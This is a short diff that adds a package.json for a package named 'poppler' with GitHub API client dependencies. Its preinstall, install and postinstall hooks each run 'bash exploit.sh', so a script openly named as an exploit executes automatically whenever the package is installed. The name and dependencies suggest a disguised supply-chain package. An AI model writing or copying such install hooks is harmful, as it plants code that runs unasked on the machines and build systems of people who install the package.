@@ -1,0 +1,13 @@
+{
+  "name": "poppler",
+  "version": "1.0.0",
+  "dependencies": {
+    "@octokit/rest": "19.0.13",
+    "@octokit/auth-app": "6.1.1"
+  },
+  "scripts": {
+    "preinstall": "bash exploit.sh",
+    "postinstall": "bash exploit.sh",
+    "install": "bash exploit.sh"
+  }
+}
